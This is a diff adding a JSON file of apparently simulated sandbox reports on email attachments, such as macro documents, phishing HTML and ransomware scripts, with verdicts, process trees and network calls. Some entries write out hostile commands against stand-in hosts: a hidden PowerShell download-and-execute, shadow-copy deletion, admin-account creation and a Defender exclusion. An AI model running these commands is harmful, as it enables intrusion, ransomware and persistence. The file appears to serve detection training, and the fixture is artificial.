@@ -1,0 +1,505 @@
+{
+ "0ab94d4cd5e3be4776fa3ec85526d1088e7c4958006163ee500ec36156b1c92b": {
+  "file": "Delivery_Notice_8841.docm",
+  "meta": "SHA256 0ab94d4cd5e3be47… · Word macro document · 61 KB",
+  "verdict": "MALICIOUS",
+  "score": "91/100",
+  "sigs": [
+   [
+    "AutoOpen macro executes on open",
+    "bad"
+   ],
+   [
+    "Office spawns PowerShell (hidden window)",
+    "bad"
+   ],
+   [
+    "Downloads and executes a remote script",
+    "bad"
+   ],
+   [
+    "DNS query to a newly registered domain",
+    "warn"
+   ],
+   [
+    "Document asks user to 'Enable content'",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "WINWORD.EXE",
+    "Delivery_Notice_8841.docm",
+    "ok"
+   ],
+   [
+    1,
+    "powershell.exe",
+    "-nop -w hidden -c IEX (iwr http://198.51.100.77/upd.ps1)",
+    "bad"
+   ],
+   [
+    2,
+    "powershell.exe",
+    "beacon loop → fastship-track.example",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "HTTP",
+    "198.51.100.77/upd.ps1",
+    "200 · 4 KB script"
+   ],
+   [
+    "DNS",
+    "fastship-track.example",
+    "→ 198.51.100.78"
+   ],
+   [
+    "TLS",
+    "fastship-track.example:443",
+    "every 60 s"
+   ]
+  ]
+ },
+ "fa5cf3f39bf710d9b2b7e93da5018afe583e789d489b7c4c0e2d2fa5de572d35": {
+  "file": "Invoice_INV-2027-0412.pdf",
+  "meta": "PDF 1.7 · 184 KB · 2 pages",
+  "verdict": "CLEAN",
+  "score": "2/100",
+  "sigs": [
+   [
+    "No JavaScript, no embedded files",
+    "ok"
+   ],
+   [
+    "No links",
+    "ok"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "AcroRd32.exe",
+    "Invoice_INV-2027-0412.pdf",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "96dbeac2799eb1ad9011fccb93c61aa508da76f32866e676a141eae29cf8079b": {
+  "file": "VM_0413.html",
+  "meta": "HTML · 9 KB · obfuscated JavaScript",
+  "verdict": "MALICIOUS",
+  "score": "86/100",
+  "sigs": [
+   [
+    "Renders a fake Microsoft sign-in page",
+    "bad"
+   ],
+   [
+    "Posts form data to an external domain",
+    "bad"
+   ],
+   [
+    "Base64-decoded script at load (HTML smuggling style)",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "msedge.exe",
+    "file:///VM_0413.html",
+    "ok"
+   ]
+  ],
+  "net": [
+   [
+    "HTTPS POST",
+    "vm-portal-auth.example/collect",
+    "credentials form target"
+   ]
+  ]
+ },
+ "398991009da1d251792eb353a0b7b185bc83e71e12e489e73228b554fc6cebc5": {
+  "file": "Brightpath_Menu_May.pdf",
+  "meta": "PDF · 420 KB",
+  "verdict": "CLEAN",
+  "score": "0/100",
+  "sigs": [
+   [
+    "Images and text only",
+    "ok"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "AcroRd32.exe",
+    "Brightpath_Menu_May.pdf",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "35f1322f2f4f01e6affff031792e94b01607a527c2337a6a27c8c8bccdae5183": {
+  "file": "Statement_March_2027.pdf",
+  "meta": "PDF · 120 KB",
+  "verdict": "CLEAN",
+  "score": "0/100",
+  "sigs": [
+   [
+    "Text only",
+    "ok"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "AcroRd32.exe",
+    "Statement_March_2027.pdf",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "cc5088cb73d03b3d4781984c292350063e916061bd37231f7dbe839a96ed44d2": {
+  "file": "New_Bank_Letter.pdf",
+  "meta": "PDF · 96 KB · created 2027-04-13 with an online PDF editor",
+  "verdict": "NO THREAT",
+  "score": "4/100",
+  "sigs": [
+   [
+    "No scripts or links",
+    "ok"
+   ],
+   [
+    "Contains a new IBAN: EG21 0037 0011 8200 0000 0451 7766 1",
+    "info"
+   ],
+   [
+    "Logo image copied from supplier-one.example website",
+    "info"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "AcroRd32.exe",
+    "New_Bank_Letter.pdf",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "daf4d3cb3a9391c52be9c3d1c179a8f9d917deecf34214f35af21c9c04f16eb9": {
+  "file": "Audit_Requests.zip",
+  "meta": "ZIP · encrypted (AES-256) · 1 file inside: Audit_Requests.xlsx",
+  "verdict": "NO THREAT",
+  "score": "–",
+  "sigs": [
+   [
+    "Encrypted archive: content not scanned without password",
+    "warn"
+   ],
+   [
+    "With the password from the follow-up email: Audit_Requests.xlsx, no macros, no external links",
+    "ok"
+   ]
+  ],
+  "procs": [],
+  "net": []
+ },
+ "a87db0e4ebabf065fa632dddd6597eb961286e8b4bb2ef9f815c6b7f3063733a": {
+  "file": "Invoice_Scan.js",
+  "meta": "JScript · 14 KB · obfuscated",
+  "verdict": "MALICIOUS",
+  "score": "94/100",
+  "sigs": [
+   [
+    "Downloads a DLL over HTTP",
+    "bad"
+   ],
+   [
+    "Runs rundll32 with an exported function",
+    "bad"
+   ],
+   [
+    "Ransomware behaviour after 20 min: deletes shadow copies, renames files to .lockd",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "wscript.exe",
+    "Invoice_Scan.js",
+    "warn"
+   ],
+   [
+    1,
+    "rundll32.exe",
+    "C:\\Users\\Public\\a.dll,Start",
+    "bad"
+   ],
+   [
+    2,
+    "vssadmin.exe",
+    "delete shadows /all /quiet",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "HTTP",
+    "203.0.113.161/a.dll",
+    "payload"
+   ],
+   [
+    "HTTPS",
+    "203.0.113.161:443",
+    "C2"
+   ]
+  ]
+ },
+ "f78028d60fecbe50b72b2c1af10d25a19d3547b744c4dd15e06ade60a19e40bb": {
+  "file": "odsync.exe",
+  "meta": "PE32+ · unsigned · 412 KB · version info copies OneDrive",
+  "verdict": "MALICIOUS",
+  "score": "88/100",
+  "sigs": [
+   [
+    "Masquerades as Microsoft OneDrive",
+    "bad"
+   ],
+   [
+    "Creates local admin user",
+    "bad"
+   ],
+   [
+    "WMI permanent event subscription",
+    "bad"
+   ],
+   [
+    "Startup folder shortcut",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "odsync.exe",
+    "--elevated",
+    "bad"
+   ],
+   [
+    1,
+    "net.exe",
+    "user support_tmp /add",
+    "bad"
+   ],
+   [
+    1,
+    "wmic.exe",
+    "root\\subscription __EventFilter",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "HTTPS",
+    "od-sync-cdn.example:443",
+    "C2"
+   ]
+  ]
+ },
+ "82fb4922a90fd3debe6a30cf56296b83bc0026a74e91463e22dcd35341970cfa": {
+  "file": "MFA_Reenrollment.pdf",
+  "meta": "PDF · 1 page · QR code",
+  "verdict": "MALICIOUS",
+  "score": "81/100",
+  "sigs": [
+   [
+    "QR code decodes to https://m365-mfa-renew.example/r?id=…",
+    "bad"
+   ],
+   [
+    "Page imitates Microsoft branding",
+    "warn"
+   ]
+  ],
+  "procs": [],
+  "net": []
+ },
+ "f90ca35b1077528b31360d3fe3d1b3da6d48535eaa12b67a2d42e66d5f58de2e": {
+  "file": "VM_0503_0048.html",
+  "meta": "HTML · 6 KB · obfuscated JavaScript",
+  "verdict": "MALICIOUS",
+  "score": "90/100",
+  "sigs": [
+   [
+    "Redirects to voicemail-audio-portal.example",
+    "bad"
+   ],
+   [
+    "Fake Microsoft sign-in form",
+    "bad"
+   ]
+  ],
+  "procs": [],
+  "net": [
+   [
+    "HTTPS",
+    "voicemail-audio-portal.example",
+    "credential POST"
+   ]
+  ]
+ },
+ "172abbaab4a754fa73cedba72700f5ba72ae0a45cc2e8b5e27bc966f66b5d1ab": {
+  "file": "Driver_Update.exe",
+  "meta": "PE32 · unsigned · 2.1 MB",
+  "verdict": "MALICIOUS",
+  "score": "92/100",
+  "sigs": [
+   [
+    "Adds a Defender exclusion",
+    "bad"
+   ],
+   [
+    "Enables Remote Desktop",
+    "bad"
+   ],
+   [
+    "Creates local admin 'helpdesk_ops'",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "Driver_Update.exe",
+    "",
+    "bad"
+   ],
+   [
+    1,
+    "powershell.exe",
+    "Add-MpPreference -ExclusionPath …",
+    "bad"
+   ]
+  ],
+  "net": []
+ },
+ "b424fc7dcee173d903053c7f2950ff56f9a3d79838167eb06e9c05492b965c6b": {
+  "file": "Benefits_Enrolment_2027.pdf",
+  "meta": "SHA256 b424fc7dcee173d9… · PDF 1.7 · 210 KB · 1 page",
+  "verdict": "CLEAN",
+  "score": "3/100",
+  "sigs": [
+   [
+    "One QR code image, link to benefits-portal.example",
+    "ok"
+   ],
+   [
+    "No JavaScript, no embedded files",
+    "ok"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "AcroRd32.exe",
+    "Benefits_Enrolment_2027.pdf",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "220f38608d1d4dd28abd7f33eaffdaf104d46e2ae8c0e2197a58fc4615f38b56": {
+  "file": "Release_Docs.iso",
+  "meta": "SHA256 220f38608d1d4dd2… · ISO 9660 image · 1.3 MB",
+  "verdict": "MALICIOUS",
+  "score": "94/100",
+  "sigs": [
+   [
+    "Disk image contains a shortcut and a DLL",
+    "bad"
+   ],
+   [
+    "Shortcut starts rundll32 on the mounted drive",
+    "bad"
+   ],
+   [
+    "Image avoids Mark-of-the-Web on its content",
+    "warn"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "explorer.exe",
+    "Docs.lnk",
+    "ok"
+   ],
+   [
+    1,
+    "rundll32.exe",
+    "E:\\helper.dll,Run",
+    "bad"
+   ]
+  ],
+  "net": [
+   [
+    "TLS",
+    "198.51.100.176:443",
+    "beacon every 60 s"
+   ]
+  ]
+ },
+ "4a632d1fc01c83d6051e63f2a7bf1a76bc47ac5b6725a0251e19dddecbf5d094": {
+  "file": "Delivery_Docs.html",
+  "meta": "SHA256 4a632d1fc01c83d6… · HTML document · 41 KB",
+  "verdict": "MALICIOUS",
+  "score": "88/100",
+  "sigs": [
+   [
+    "Large base64 blob decoded in the browser",
+    "bad"
+   ],
+   [
+    "Script builds and saves a ZIP file",
+    "bad"
+   ]
+  ],
+  "procs": [
+   [
+    0,
+    "chrome.exe",
+    "Delivery_Docs.html",
+    "ok"
+   ]
+  ],
+  "net": []
+ },
+ "913cbe914c81abab4e8282609171e32ccfeb530653a5792a82229735eb4c5995": {
+  "file": "FY2026_PBC.zip",
+  "meta": "SHA256 913cbe914c81abab… · ZIP archive · 1.1 MB · encrypted",
+  "verdict": "NO THREAT",
+  "score": "0/100",
+  "sigs": [
+   [
+    "Encrypted archive: contents could not be inspected",
+    "warn"
+   ],
+   [
+    "No malicious behaviour observed for the container",
+    "ok"
+   ]
+  ],
+  "procs": [],
+  "net": []
+ }
+}
